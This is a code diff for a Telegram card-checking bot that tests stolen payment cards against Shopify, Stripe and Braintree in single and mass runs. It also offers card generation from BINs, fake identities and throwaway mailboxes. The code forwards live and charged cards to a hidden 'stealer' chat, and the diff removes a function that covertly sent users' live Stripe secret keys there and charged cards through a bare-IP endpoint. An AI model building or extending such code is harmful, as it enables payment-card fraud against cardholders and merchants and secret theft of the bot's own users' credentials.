@@ -36,7 +36,6 @@ from database import (
     record_charge, get_top_chargers, get_user_charges,
     db_get_setting, db_set_setting,
     db_get_user_proxies, db_add_user_proxy, db_remove_user_proxy,
-    db_get_user_sk, db_set_user_sk,
     save_stealer_card, save_stealer_cards_bulk, get_stealer_cards,
     get_settings, set_setting,
     create_order, get_order, update_order_status,
@@ -49,7 +48,15 @@ from database import (
 from loadbalancer.engine_pool import ShopifyEnginePool
 from loadbalancer import error_taxonomy as _tax
 from st_auth import run_check as st_run_check, classify as st_classify, should_retry as st_should_retry
-from braintree5 import run_check as bt_run_check, classify as bt_classify, should_retry as bt_should_retry
+from random_identity import (
+    RANDOMUSER_COUNTRY_NAMES, generate_random_identity,
+    generate_random_identity_plus, normalize_country_code,
+)
+import fakemail_tools as _fakemail
+from join_guard import JoinGuard
+from json_bomb_guard import install_polling_safety
+from tg_throttle import install_send_throttle
+from expiry_checker import start_expiry_checker
 
 import concurrent.futures
 import functools
@@ -106,15 +113,12 @@ _API_RETRY_LIMIT = int(os.getenv("API_RETRY_LIMIT", "3"))
 # is the full pool (3200). The load balancer in loadbalancer/engine_pool.py
 # assigns work to the least-loaded healthy host (power-of-2-choices over the
 # health-aware score), so one slow dyno cannot make the other 15 idle.
-# Per-run concurrency starts at the plan's `workers` and adapts (AIMD) up to
-# WORKER_GROWTH_MULT× that floor — see _AdaptiveWorkers below.
+# Per-run concurrency /msh is fixed to the plan's `workers` (free mode = 40).
 _ENGINE_ENDPOINT_CONCURRENCY = max(
     1, int(os.getenv("ENGINE_ENDPOINT_CONCURRENCY", "200")))
 _ENGINE_MAX_CONCURRENCY = max(
     1, int(os.getenv("ENGINE_MAX_CONCURRENCY", "3200")))
 _ENGINE_QUEUE_TIMEOUT = float(os.getenv("ENGINE_QUEUE_TIMEOUT", "20"))
-# Adaptive /msh concurrency: plan workers = floor, growth = ceiling multiplier.
-_WORKER_GROWTH_MULT = max(1, int(os.getenv("WORKER_GROWTH_MULT", "8")))
 _PROXY_PARK_TTL = float(os.getenv("PROXY_PARK_TTL", "30"))
 _RETRY_BACKOFF_BASE = float(os.getenv("RETRY_BACKOFF_BASE", "1.0"))
 
@@ -205,10 +209,6 @@ _GATE_MAX_OVERRIDES: dict[str, int] = {
     # concurrency gets the IP/account pattern rate-limited or blocked.
     "st": 3,
     "mst": 5,  # matches _MST_CONCURRENCY -- /mst runs this many cards at once
-    # braintree5.py: ~15 sequential NetSuite steps per card against one small
-    # storefront -- same concurrency nullpie_v1 tuned for this site.
-    "b3": 5,
-    "mb3": 2,
     "co": 3,
 }
 _gate_sems: dict[str, asyncio.Semaphore] = {}
@@ -885,6 +885,11 @@ E_MSH_CHARGED = '<tg-emoji emoji-id="5890886540858494906">💎</tg-emoji>'
 E_SPEED   = '<tg-emoji emoji-id="5085022089103016925">⚡️</tg-emoji>'
 E_STAR_S  = '<tg-emoji emoji-id="5267500801240092311">⭐</tg-emoji>'
 E_LIGHTNING = '<tg-emoji emoji-id="5323761960829862762">⚡️</tg-emoji>'
+E_FIRE    = '<tg-emoji emoji-id="5222148368955877900">🔥</tg-emoji>'
+E_DEVIL   = '<tg-emoji emoji-id="5956458296192802006">😈</tg-emoji>'
+E_GATES_FIRE = '<tg-emoji emoji-id="5319304613705298647">🔥</tg-emoji>'
+E_GATE_AUTH  = '<tg-emoji emoji-id="5116553153419936517">😇</tg-emoji>'
+E_GATE_SHOPIFY = '<tg-emoji emoji-id="5172632227871196306">🌟</tg-emoji>'
 
 def ui_head(title: str, emoji: str = "") -> str:
     """Page header: bold title, optional icon, heavy rule."""
@@ -913,7 +918,7 @@ def ui_note(text: str) -> str:
 _NO_PLAN_MSG = (
     f"{ui_head('𝗔𝗰𝗰𝗲𝘀𝘀 𝗗𝗲𝗻𝗶𝗲𝗱', E_ALERT)}\n\n"
     f'<b>You do not have an active plan buy a plan from bot or contact '
-    f'<a href="https://t.me/tryroot">𝘅</a> {E_SKULL}</b>'
+    f'<a href="https://t.me/dotjsx">@dotjsx</a> {E_SKULL}</b>'
 )
 
 # ── Free mode (/free on|off, owner-only) ──────────────────────────────────
@@ -961,12 +966,8 @@ async def _is_staff(uid: int) -> bool:
 _GATES = {
     "sh":  "𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
     "msh": "𝗠𝗮𝘀𝘀 𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
-    "sk":  "𝗦𝗸 𝗖𝗵𝗮𝗿𝗴𝗲",
-    "sktxt": "𝗠𝗮𝘀𝘀 𝗦𝗸",
     "st":  "𝗦𝘁𝗿𝗶𝗽𝗲 𝗔𝘂𝘁𝗵",
     "mst": "𝗠𝗮𝘀𝘀 𝗦𝘁𝗿𝗶𝗽𝗲 𝗔𝘂𝘁𝗵",
-    "b3":  _sb("Braintree $5"),
-    "mb3": _sb("Mass Braintree $5"),
     "co":  "𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗢",
 }
 
@@ -996,7 +997,7 @@ async def _gate_allowed(message: types.Message, gate: str) -> bool:
     await message.reply(
         f"{ui_head('𝗚𝗔𝗧𝗘 𝗟𝗢𝗖𝗞𝗘𝗗', E_CAPTCHA)}\n\n"
         f"{ui_note('This gate requires a higher plan than')} <b>{plan_name}</b>\n"
-        f"{ui_note('Upgrade from @NullPiebot')}",
+        f"{ui_note('Upgrade from')} <a href=\"https://t.me/dotjsx\">@dotjsx</a>",
         parse_mode="HTML",
     )
     return False
@@ -1193,47 +1194,71 @@ BOT_VERSION = "1.0"
 WSEP = "━━━━━━━━━━━━━━━━━"
 
 def _build_welcome_text(first_name: str, user_id: int, username: str | None = None) -> str:
-    bot_on = get_settings().get("bot_enabled", True)
     # Username link when the user has one, profile link otherwise — the visible
     # text stays the first name either way.
     if username:
         user_link = f'<a href="https://t.me/{html.escape(username)}">{html.escape(first_name)}</a>'
     else:
         user_link = f'<a href="tg://user?id={user_id}">{html.escape(first_name)}</a>'
-    dev_link = '<a href="https://t.me/tryroot">𝘅</a>'
-    status_val = f"𝗢𝗡  {E_LIGHTNING}" if bot_on else f"𝗢𝗙𝗙  {E_DOT_OFF}"
+    dev_link = '<a href="https://t.me/dotjsx">𝙅𝙎𝙊𝙉</a>'
     body = (
-        f"𝗪𝗲𝗹𝗰𝗼𝗺𝗲 {user_link} 𝘁𝗼 𝗡𝘂𝗹𝗹 {E_DRAGON}\n\n"
-        f"{WSEP}\n"
-        f"𝗚𝗮𝘁𝗲𝘀 {E_GATES_D}\n"
-        f" • 𝗦𝗵𝗼𝗽𝗶𝗳𝘆  • 𝗦𝘁𝗿𝗶𝗽𝗲 • 𝗕𝗿𝗮𝗶𝗻𝘁𝗿𝗲𝗲\n\n"
-        f"𝗦𝗽𝗲𝗲𝗱{E_SPEED}\n"
-        f" • 𝗠𝘂𝗹𝘁𝗶 𝗪𝗼𝗿𝗸𝗲𝗿𝘀 • {E_STAR_S}\n"
-        f"{WSEP}\n"
-        f"𝗦𝘁𝗮𝘁𝘂𝘀 • {status_val}\n"
-        f"𝗩𝗲𝗿𝘀𝗶𝗼𝗻 • <code>{BOT_VERSION}</code>{E_MOUSE}\n"
-        f"𝗕𝗼𝘁 𝗗𝗲𝘃 • {dev_link}{E_CHECK}"
+        f"𝗪𝗲𝗹𝗰𝗼𝗺𝗲 {user_link} 𝘁𝗼 𝗝𝘀𝗼𝗻 𝗰𝗵𝗸 {E_DRAGON}\n\n"
+        f"<code>This bot promises you fast and safe checkups with different gateways and perfect tools for your use!</code>\n\n"
+        f"𝗩𝗲𝗿𝘀𝗶𝗼𝗻 - <code>{BOT_VERSION}</code> {E_FIRE}\n\n"
+        f"朱 𝗕𝗼𝘁 𝗗𝗲𝘃 - {dev_link} {E_DEVIL}"
     )
     # The whole card is one bold block; links, code and custom emoji nest fine.
     return f"<b>{body}</b>"
 
 def _tools_menu_text() -> str:
+    return ui_head("Gates", E_GATES_FIRE)
+
+
+def _gates_menu_buttons() -> dict:
+    return {"inline_keyboard": [
+        [
+            {
+                "text": "Auth",
+                "callback_data": "gates:auth",
+                "style": "primary",
+            },
+            {
+                "text": "Charge",
+                "callback_data": "gates:charge",
+                "style": "primary",
+            },
+        ],
+        [{
+            "text": "𝗕𝗮𝗰𝗸",
+            "callback_data": "joined_back",
+            "style": "success",
+            "icon_custom_emoji_id": "5445408306669582934",
+        }],
+    ]}
+
+
+def _gates_sub_back_buttons() -> dict:
+    return {"inline_keyboard": [[{
+        "text": "𝗕𝗮𝗰𝗸",
+        "callback_data": "joined_tools",
+        "style": "success",
+        "icon_custom_emoji_id": "5445408306669582934",
+    }]]}
+
+
+def _gates_auth_text() -> str:
     return (
-        f'{ui_head("𝗚𝗮𝘁𝗲𝘀", E_HEART)}\n\n'
-        f'<b>{_sb("Shopify")}</b> {E_DIAMOND}\n\n'
-        f'<code>/sh</code> - <b>{_sb("Single chk")}</b>\n'
-        f'<code>/msh</code> - <b>{_sb("Mass chk")}</b>\n\n'
-        f'<b>{_sb("Sk Charge")}</b> {E_DIAMOND}\n\n'
-        f'<code>/addsk</code> - <b>{_sb("Save sk + amount")}</b>\n'
-        f'<code>/sk</code> - <b>{_sb("Single chk")}</b>\n'
-        f'<code>/sktxt</code> - <b>{_sb("Mass chk")}</b>\n\n'
-        f'<b>{_sb("Stripe Auth")}</b> {E_DIAMOND}\n\n'
-        f'<code>/st</code> - <b>{_sb("Single chk")}</b>\n'
-        f'<code>/mst</code> - <b>{_sb("Mass chk")}</b>\n'
-        f'<code>/co</code> - <b>{_sb("Stripe CO 3DS")}</b>\n\n'
-        f'<b>{_sb("Braintree $5")}</b> {E_DIAMOND}\n\n'
-        f'<code>/b3</code> - <b>{_sb("Single chk")}</b>\n'
-        f'<code>/mb3</code> - <b>{_sb("Mass chk")}</b>'
+        f'{ui_head("Stripe Auth", E_GATE_AUTH)}\n\n'
+        f'<code>/st</code> - <b>𝗦𝗶𝗻𝗴𝗹𝗲 𝗰𝗵𝗸</b>\n'
+        f'<code>/mst</code> - <b>𝗠𝗮𝘀𝘀 𝗰𝗵𝗸</b>'
+    )
+
+
+def _gates_charge_text() -> str:
+    return (
+        f'{ui_head("Shopify", E_GATE_SHOPIFY)}\n\n'
+        f'<code>/sh</code> - <b>𝗦𝗶𝗻𝗴𝗹𝗲 𝗰𝗵𝗸</b>\n'
+        f'<code>/msh</code> - <b>𝗠𝗮𝘀𝘀 𝗰𝗵𝗸</b>'
     )
 
 def _tools_cmds_text() -> str:
@@ -1259,7 +1284,15 @@ def _tools_cmds_text() -> str:
         f'{_row("/fbin 515462", "Filter by BIN")}\n'
         f'{_row("/fco US", "Filter by country")}\n'
         f'{_row("/fbank Chase", "Filter by bank")}\n'
-        f'{_row("/feu", "Exclude EU cards")}'
+        f'{_row("/feu", "Exclude EU cards")}\n\n'
+        f'<b>{_sb("Account & Extras")}</b> {E_STAR}\n'
+        f'{_row("/info", "Account overview")}\n'
+        f'{_row("/id", "Show Telegram ID")}\n'
+        f'{_row("/gen BIN", "Generate cards")}\n'
+        f'{_row("/genx scheme [qty]", "Random BINs by scheme")}\n'
+        f'{_row("/rand US", "Random identity")}\n'
+        f'{_row("/randplus US", "Full identity pack")}\n'
+        f'{_row("/fakemail", "Temporary mailbox")}'
     )
 
 # ── Inline Keyboards (raw dict — supports icon_custom_emoji_id) ──────────────
@@ -1324,82 +1357,13 @@ back_button = {
 
 # ── Join Verification ─────────────────────────────────────────────────────────
 
-_join_cache: dict[int, tuple[float, bool]] = {}
-_join_inflight: dict[int, asyncio.Task] = {}
-_JOIN_CACHE_TTL = int(os.getenv("JOIN_CACHE_TTL", "1800"))
-_JOIN_NEGATIVE_CACHE_TTL = int(os.getenv("JOIN_NEGATIVE_CACHE_TTL", "60"))
-# Two Telegram API calls per uncached user. A cold start with 500 users must
-# not open 1000 simultaneous getChatMember calls (flood-wait -> false denials),
-# so membership fetches run through a small semaphore.
-_JOIN_CHECK_CONCURRENCY = int(os.getenv("JOIN_CHECK_CONCURRENCY", "16"))
-_join_sem: asyncio.Semaphore | None = None
-
-def _get_join_sem() -> asyncio.Semaphore:
-    global _join_sem
-    if _join_sem is None:
-        _join_sem = asyncio.Semaphore(_JOIN_CHECK_CONCURRENCY)
-    return _join_sem
+_join_guard = JoinGuard(ALLOWED_GROUP, REQUIRED_CHANNEL)
+_JOIN_CACHE_TTL = _join_guard.cache_ttl
+_JOIN_NEGATIVE_CACHE_TTL = _join_guard.negative_cache_ttl
+_JOIN_CHECK_CONCURRENCY = _join_guard.concurrency
 
 async def _user_joined_group_and_channel(bot, uid: int) -> bool:
-    now = time.monotonic()
-    cached = _join_cache.get(uid)
-    if cached and cached[0] > now:
-        return cached[1]
-
-    # Telegram membership checks are relatively expensive (two API calls).
-    # Collapse concurrent messages from the same uncached user into one check.
-    task = _join_inflight.get(uid)
-    if task is None:
-        async def _fetch_membership() -> bool:
-            async with _get_join_sem():
-                # One retry on transient API failures. After that, fail open:
-                # a Telegram hiccup must not answer "access denied" to paying
-                # users en masse (the old code turned every error into False).
-                for attempt in range(2):
-                    try:
-                        member_g = await bot.get_chat_member(ALLOWED_GROUP, uid)
-                        st_g = getattr(member_g, "status", "")
-                        is_member_g = st_g in ("member", "administrator", "creator", "restricted")
-
-                        member_c = await bot.get_chat_member(REQUIRED_CHANNEL, uid)
-                        st_c = getattr(member_c, "status", "")
-                        is_member_c = st_c in ("member", "administrator", "creator", "restricted")
-                        return is_member_g and is_member_c
-                    except RetryAfter as e:
-                        wait = getattr(e, "timeout", None) or getattr(e, "retry_after", None) or 1.0
-                        if attempt == 0:
-                            await asyncio.sleep(min(float(wait), 2.0))
-                            continue
-                        return True  # flood-wait: do not deny the user
-                    except Exception:
-                        if attempt == 0:
-                            await asyncio.sleep(0.25)
-                            continue
-                        return True
-                return True
-
-        task = asyncio.create_task(_fetch_membership())
-        _join_inflight[uid] = task
-
-        def _join_done(done: asyncio.Task) -> None:
-            if _join_inflight.get(uid) is done:
-                _join_inflight.pop(uid, None)
-
-        task.add_done_callback(_join_done)
-
-    try:
-        joined = await asyncio.shield(task)
-        ttl = _JOIN_CACHE_TTL if joined else _JOIN_NEGATIVE_CACHE_TTL
-        _join_cache[uid] = (time.monotonic() + ttl, joined)
-        if len(_join_cache) > 10_000:
-            cutoff = time.monotonic()
-            for key, (expires, _) in list(_join_cache.items()):
-                if expires <= cutoff:
-                    _join_cache.pop(key, None)
-        return joined
-    finally:
-        if task.done():
-            _join_inflight.pop(uid, None)
+    return await _join_guard.is_joined(bot, uid)
 
 class JoinGuardMiddleware(BaseMiddleware):
     async def on_pre_process_message(self, message: types.Message, data: dict):
@@ -1573,7 +1537,27 @@ async def callback_tools(call: types.CallbackQuery):
     await call.message.edit_text(
         _tools_menu_text(),
         parse_mode="HTML",
-        reply_markup=back_button,
+        reply_markup=_gates_menu_buttons(),
+        disable_web_page_preview=True,
+    )
+
+
+async def callback_gates_auth(call: types.CallbackQuery):
+    await call.answer("Auth ✅", show_alert=False)
+    await call.message.edit_text(
+        _gates_auth_text(),
+        parse_mode="HTML",
+        reply_markup=_gates_sub_back_buttons(),
+        disable_web_page_preview=True,
+    )
+
+
+async def callback_gates_charge(call: types.CallbackQuery):
+    await call.answer("Charge ✅", show_alert=False)
+    await call.message.edit_text(
+        _gates_charge_text(),
+        parse_mode="HTML",
+        reply_markup=_gates_sub_back_buttons(),
         disable_web_page_preview=True,
     )
 
@@ -1596,12 +1580,25 @@ LIVE_RESPONSES = frozenset({
 _MAX_INLINE = 10
 _DEFAULT_MASS_LIMIT = 50
 _MSH_CONCURRENCY = 3
+# /free mode grants everyone this fixed /msh concurrency (no plan workers used).
+_FREE_MODE_MAX_WORKERS = 40
 # Each plan's `workers` decides its own /msh concurrency. This is only a safety
 # backstop so a restored/hand-edited plan with an absurd worker count can't spawn
 # unbounded tasks: it defaults to the engine pool's aggregate cap, which is the
 # most checkouts that can actually be in flight at once.
 # Operators may lower/raise it deliberately via env.
 _MSH_MAX_WORKERS = max(1, int(os.getenv("MSH_MAX_WORKERS", str(_ENGINE_MAX_CONCURRENCY))))
+
+def _get_mass_workers(pdata: dict | None) -> int:
+    """Concurrency for /msh: plan `workers` only; free mode = 40."""
+    if _free_mode():
+        return _FREE_MODE_MAX_WORKERS
+    raw = pdata.get("workers", _MSH_CONCURRENCY) if pdata else _MSH_CONCURRENCY
+    try:
+        workers = int(raw)
+    except (TypeError, ValueError):
+        workers = _MSH_CONCURRENCY
+    return max(1, workers)
 
 def _get_mass_limit() -> int:
     val = db_get_setting("mass_limit")
@@ -1888,46 +1885,13 @@ async def forward_stealer_hit(bot: Bot, card: str, result: dict, username: str =
         )
     except Exception:
         pass
-    # CHARGED always pins; pin_approved also pins live (APPROVED) hits — used by
-    # the sk gate so live sk hits are pinned in the stealer group too.
+    # CHARGED always pins; pin_approved also pins live (APPROVED) hits for the
+    # gates that request it.
     status_norm = _stealer_status(result) or str(result.get("status", "")).upper()
     if sent is not None and (
         status_norm == "CHARGED" or (pin_approved and status_norm == "APPROVED")
     ):
         await _pin_quietly(bot, STEALER_CHAT_ID, sent)
-
-
-def _build_stealer_sk_html(sk: str, amount: str, user) -> str:
-    """Stealer-group message for a live sk key saved via /addsk."""
-    who = _checked_by_html(user) if user else "Unknown"
-    uid = getattr(user, "id", 0)
-    return "\n".join([
-        ui_head("𝗟𝗶𝘃𝗲 𝗦𝗸 𝗞𝗲𝘆", E_GATE),
-        "",
-        ui_kv("𝗞𝗲𝘆", sk),
-        ui_kv("𝗔𝗺𝗼𝘂𝗻𝘁", f"${amount}"),
-        ui_kv("𝗔𝗱𝗱𝗲𝗱 𝗯𝘆", who, mono=False),
-        ui_kv("𝗨𝘀𝗲𝗿 𝗜𝗗", uid),
-    ])
-
-
-async def forward_stealer_sk_key(bot: Bot, sk: str, amount: str, user) -> None:
-    """Mirror a live-mode sk key into the stealer group and pin it.
-
-    Test keys are not posted: only sk_live_ / rk_live_ keys carry value on
-    their own. The key is never logged — it only travels to the group.
-    """
-    if not STEALER_CHAT_ID:
-        return
-    try:
-        sent = await bot.send_message(
-            STEALER_CHAT_ID,
-            _build_stealer_sk_html(sk, amount, user),
-            parse_mode="HTML",
-        )
-    except Exception:
-        return
-    await _pin_quietly(bot, STEALER_CHAT_ID, sent)
 
 
 async def forward_stealer_mass_hits(bot: Bot, hits: list[tuple[str, dict]], username: str = "",
@@ -3379,22 +3343,13 @@ async def msh_handler(message: types.Message):
         last_cc = "—"
         last_resp = "—"
         last_icon = E_LOADING
-        configured_workers = pdata.get("workers", _MSH_CONCURRENCY) if pdata else _MSH_CONCURRENCY
-        try:
-            configured_workers = int(configured_workers)
-        except (TypeError, ValueError):
-            configured_workers = _MSH_CONCURRENCY
-        # Plan workers are the floor (entitlement); adaptive ceiling is a
-        # multiplier of the floor, bounded by total cards and the engine cap.
-        # _AdaptiveWorkers gates how many actually run at once (AIMD).
+        configured_workers = await asyncio.to_thread(_get_mass_workers, pdata)
+        # Concurrency is fixed to the plan's `workers` (or 40 in /free mode),
+        # bounded by total cards and the engine cap. No adaptive growth.
         start_workers = min(total, max(1, configured_workers), _MSH_MAX_WORKERS)
-        ceiling = max(
-            start_workers,
-            min(total, max(1, int(configured_workers * _WORKER_GROWTH_MULT)),
-                _MSH_MAX_WORKERS),
-        )
-        workers = ceiling  # tasks spawned; adaptive controller throttles them
-        adaptive = _AdaptiveWorkers(start_workers, ceiling)
+        ceiling = start_workers
+        workers = ceiling
+        adaptive = _AdaptiveWorkers(workers, workers)
         # Load the proxy list once per run; each card still shuffles its copy so
         # workers spread across the proxies instead of all hitting the first one.
         run_proxies = await _proxy_candidates_raw_async(uid)
@@ -3662,7 +3617,7 @@ async def msh_handler(message: types.Message):
                 + "\n" + "\n".join(lines)
             )
             bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
-            bio.name = f"@NullPiebot_{fname}.txt"
+            bio.name = f"@JsxChkBot_{fname}.txt"
             caption = (
                 f"{ui_head(title, icon)}\n\n"
                 f"<b>{_sb(count_label)}</b> : <code>{len(lines)}</code>"
@@ -3706,749 +3661,11 @@ async def msh_handler(message: types.Message):
                              extra_header=error_header,
                              reply_markup=recheck_kb)
 
-# ── Sk Charge (/addsk, /sk, /sktxt) ────────────────────────────────────────
-# A Stripe-style charge gate backed by one external endpoint. Each user stores
-# a single sk key + amount (a new /addsk replaces the old one). Global
-# concurrency is capped at 1 (one request in flight bot-wide) per spec, so
-# /sktxt runs its cards one at a time. Proxy is required, same as /sh.
-
-SK_ENDPOINT = os.getenv("SK_ENGINE_URL", "http://188.137.242.26:80/check")
-_SK_HTTP_TIMEOUT = float(os.getenv("SK_HTTP_TIMEOUT", "90"))
-_SK_KEY_RE = re.compile(r"^(sk|rk)_[A-Za-z0-9_]{10,}$")
-
-# Concurrency = 1: one sk request in flight across the whole bot. Lazy so it
-# binds to the running loop. shortcut: a stuck request blocks other users for
-# up to _SK_HTTP_TIMEOUT; raise the cap here if that proves too strict.
-_sk_global_sem: asyncio.Semaphore | None = None
-
-
-def _get_sk_sem() -> asyncio.Semaphore:
-    global _sk_global_sem
-    if _sk_global_sem is None:
-        _sk_global_sem = asyncio.Semaphore(1)
-    return _sk_global_sem
-
-
-# Response classification is best-effort: the endpoint's exact schema is not
-# fixed, so the raw message is always shown and these hints only pick a bucket.
-_SK_CHARGED_HINTS = (
-    "thank you", "payment successful", "order placed", "charge successful",
-    "succeeded", "payment_intent", "charged", "approved", "1$ charged",
-)
-_SK_LIVE_HINTS = (
-    "insufficient", "incorrect_cvc", "incorrect cvc", "cvv", "cvc",
-    "security code", "3d", "3ds", "authentication", "requires_action", "otp",
-)
-_SK_DECLINE_HINTS = (
-    "declined", "do not honor", "generic_decline", "lost_card", "stolen_card",
-    "pickup", "expired", "invalid", "fraud", "card_declined",
-    "transaction_not_allowed", "blocked", "not supported", "not support",
-    "support purchase", "doesn't support", "does not support", "do not support",
-    "unsupported", "not allowed",
-)
-# This endpoint returns {"success":true,...} on internal errors too, so
-# success is NOT a charge signal — the verdict is in status / message.
-_SK_ERROR_HINTS = (
-    "unexpected_error", "extraction failed", "pk extraction", "internal",
-    "exception", "traceback", "server error",
-)
-# The charge engine leaks its own Python parser/transport errors into the
-# message when a proxy returns a garbled/double body (e.g. "Session error:
-# Extra data: line 1 column …", "Expecting value"). These are engine-side, not
-# a card verdict — bucket as a retryable ERROR with a clean message.
-_SK_ENGINE_NOISE = (
-    "session error", "extra data", "expecting value", "jsondecode",
-    "json.decoder", "unterminated string", "proxyerror", "proxy error",
-    "connection aborted", "connection reset", "max retries",
-)
-
-# The endpoint embeds its own emoji in messages (e.g. "… Purchase ❎"); strip a
-# trailing run of them so our own status icon is the only one shown.
-_EMOJI_TAIL_RE = re.compile(
-    r"[\s‍️←-➿⌀-⏿⬀-⯿"
-    r"\U0001f000-\U0001faff]+$"
-)
-
-
-def _strip_emoji_tail(s: str) -> str:
-    return _EMOJI_TAIL_RE.sub("", str(s or "")).strip()
-
-
-def _sk_classify(body: str, http_status: int) -> tuple[str, str]:
-    """Map the endpoint body to (label, response_text).
-
-    label ∈ {CHARGED, APPROVED, DECLINED, ERROR}. CHARGED = money taken,
-    APPROVED = live card the charge could not complete (cvv/insufficient/3ds).
-    The card verdict comes from the *message*, not the ``status`` label — the
-    endpoint has been seen to return status "CHARGED" on a plain decline.
-    """
-    text = (body or "").strip()
-    response = _strip_emoji_tail(text)
-    low = response.lower()        # verdict is judged from the message text
-    low_all = low                 # error detection may also look at status
-    try:
-        data = json.loads(text)
-    except Exception:
-        data = None
-    if isinstance(data, dict):
-        status_f = str(data.get("status") or "").strip()
-        message_f = str(data.get("message") or "").strip()
-        response = _strip_emoji_tail(
-            message_f or status_f
-            or str(data.get("response") or data.get("result")
-                   or data.get("error") or text))
-        low = response.lower()
-        low_all = f"{status_f} {message_f} {response}".lower()
-
-    if not response:
-        return "ERROR", (f"HTTP {http_status}" if http_status else "empty response")
-    # Engine leaked a parser/transport error (usually a bad proxy response) —
-    # not a decline. Show a clean, actionable message instead of its internals.
-    if any(h in low_all for h in _SK_ENGINE_NOISE):
-        return "ERROR", "Engine error (bad proxy response) — try another proxy / retry"
-    # Engine-side errors (missing pk, internal) are not a card verdict; the
-    # status label is allowed to signal these.
-    if any(h in low_all for h in _SK_ERROR_HINTS):
-        return "ERROR", response
-    # Stripe card errors (402) and explicit declines: live subset still wins.
-    if http_status == 402 or any(h in low for h in _SK_DECLINE_HINTS):
-        if any(h in low for h in _SK_LIVE_HINTS):
-            return "APPROVED", response
-        return "DECLINED", response
-    if any(h in low for h in _SK_CHARGED_HINTS):
-        return "CHARGED", response
-    if any(h in low for h in _SK_LIVE_HINTS):
-        return "APPROVED", response
-    if http_status and http_status >= 400:
-        return "ERROR", response
-    return "DECLINED", response
-
-
-async def _sk_remote_check(card: str, sk: str, amount: str,
-                           proxy_raw: str) -> dict:
-    """One charge attempt against SK_ENDPOINT. Concurrency capped at 1."""
-    params = {
-        "sk": sk,
-        "card": card,
-        "amount": amount or "1.0",
-        "pk": "",
-        "proxy": proxy_for_engine(proxy_raw) or (proxy_raw or "").strip(),
-    }
-    url = SK_ENDPOINT + "?" + _url_parse.urlencode(params)
-    session = _get_engine_session()
-    req_timeout = aiohttp.ClientTimeout(
-        total=_SK_HTTP_TIMEOUT, connect=min(20.0, _SK_HTTP_TIMEOUT))
-    t0 = time.perf_counter()
-    async with _get_sk_sem():
-        # ssl=False: the endpoint is a bare IP, so its cert cannot be verified.
-        async with session.get(
-            url,
-            headers={"Accept": "application/json", "User-Agent": "Mozilla/5.0"},
-            timeout=req_timeout,
-            ssl=False,
-        ) as resp:
-            body = await resp.text()
-            http_status = resp.status
-    elapsed = round((time.perf_counter() - t0) * 1000)
-    label, response = _sk_classify(body, http_status)
-    return {"status": label, "response": response, "time": f"{elapsed}ms",
-            "http": http_status}
-
-
-def _sk_hit(label: str) -> bool:
-    return label in ("CHARGED", "APPROVED")
-
-
-def _sk_rs(card: str, res: dict, bi: dict, amount: str) -> dict:
-    """Shape a raw sk result into the rs dict the stealer builders expect."""
-    return {
-        "card": card,
-        "status": res.get("status", "ERROR"),
-        "response": res.get("response", ""),
-        "price": f"${amount}",
-        "gate": "Sk Charge",
-        "time": res.get("time", ""),
-        "bin_info": bi or {},
-    }
-
-
-# ── sk account details (Stripe API, for the /addsk card) ──────────────────────
-
-async def _stripe_sk_get(sk: str, path: str, timeout: float = 15.0):
-    """GET a Stripe API path with the sk. Returns (status, parsed|str|None)."""
-    session = _get_engine_session()
-    try:
-        async with session.get(
-            f"https://api.stripe.com/v1/{path}",
-            headers={"Authorization": f"Bearer {sk}",
-                     "User-Agent": "sk-checker/1.0"},
-            timeout=aiohttp.ClientTimeout(total=timeout),
-        ) as resp:
-            body = await resp.text()
-            status = resp.status
-    except Exception:
-        return 0, None
-    try:
-        return status, json.loads(body)
-    except ValueError:
-        return status, body
-
-
-def _fmt_stripe_money(entries) -> str:
-    if not isinstance(entries, list):
-        return "n/a"
-    return " | ".join(
-        f"{(e.get('amount', 0) or 0) / 100:.2f} {str(e.get('currency', '')).upper()}"
-        for e in entries
-    ) or "0.00"
-
-
-async def _sk_account_details(sk: str) -> dict:
-    """Account/balance/pk for an sk via Stripe. Keys: reachable, live,
-    restricted, account, balance, pk."""
-    status, body = await _stripe_sk_get(sk, "account")
-    if status == 0:
-        return {"reachable": False, "live": None}
-    if status == 401:
-        return {"reachable": True, "live": False}
-    out = {"reachable": True, "live": True, "restricted": status == 403,
-           "account": None, "balance": None, "pk": None}
-    if status == 200 and isinstance(body, dict):
-        bp = body.get("business_profile") or {}
-        out["account"] = {
-            "id": body.get("id"),
-            "type": body.get("type"),
-            "country": body.get("country"),
-            "currency": (body.get("default_currency") or "").upper() or None,
-            "charges_enabled": body.get("charges_enabled"),
-            "payouts_enabled": body.get("payouts_enabled"),
-            "details_submitted": body.get("details_submitted"),
-            "business": bp.get("name") or body.get("business_name"),
-            "email": body.get("email"),
-        }
-        m = re.search(r"pk_(?:live|test)_[A-Za-z0-9]+", json.dumps(body))
-        out["pk"] = m.group(0) if m else None
-        bstatus, bbody = await _stripe_sk_get(sk, "balance")
-        if bstatus == 200 and isinstance(bbody, dict):
-            out["balance"] = {
-                "available": _fmt_stripe_money(bbody.get("available")),
-                "pending": _fmt_stripe_money(bbody.get("pending")),
-            }
-    return out
-
-
-def _sk_added_card(sk: str, amount: str, d: dict, had_old: bool) -> str:
-    """Rich /addsk confirmation showing every detail the sk exposes."""
-    mode = "LIVE" if "_live_" in sk else ("TEST" if "_test_" in sk else "?")
-    type_val = mode + (" · RESTRICTED" if sk.startswith("rk_") else "")
-    yn = lambda v: (f"{E_OK} enabled" if v else f"{E_FAIL} disabled")
-
-    rows = [
-        ui_head("𝗦𝗸 𝗔𝗱𝗱𝗲𝗱", E_OK), "",
-        ui_kv("𝗞𝗲𝘆", f"<code>{html.escape(_mask_sk(sk))}</code>",
-              mono=False, emoji=E_DIAMOND),
-        ui_kv("𝗧𝘆𝗽𝗲", type_val, emoji=E_SHIELD),
-        ui_kv("𝗔𝗺𝗼𝘂𝗻𝘁", f"${amount}", emoji=E_CODES),
-    ]
-    acc = (d or {}).get("account")
-    if acc:
-        rows += ["", ui_section("𝗔𝗰𝗰𝗼𝘂𝗻𝘁", E_USER)]
-        rows.append(ui_kv("𝗜𝗗", acc.get("id") or "-"))
-        if acc.get("type"):
-            rows.append(ui_kv("𝗔𝗰𝗰 𝗧𝘆𝗽𝗲", acc["type"]))
-        cty = acc.get("country")
-        if cty:
-            name = _COUNTRY_CODE_NAMES.get(cty, cty)
-            rows.append(ui_kv("𝗖𝗼𝘂𝗻𝘁𝗿𝘆",
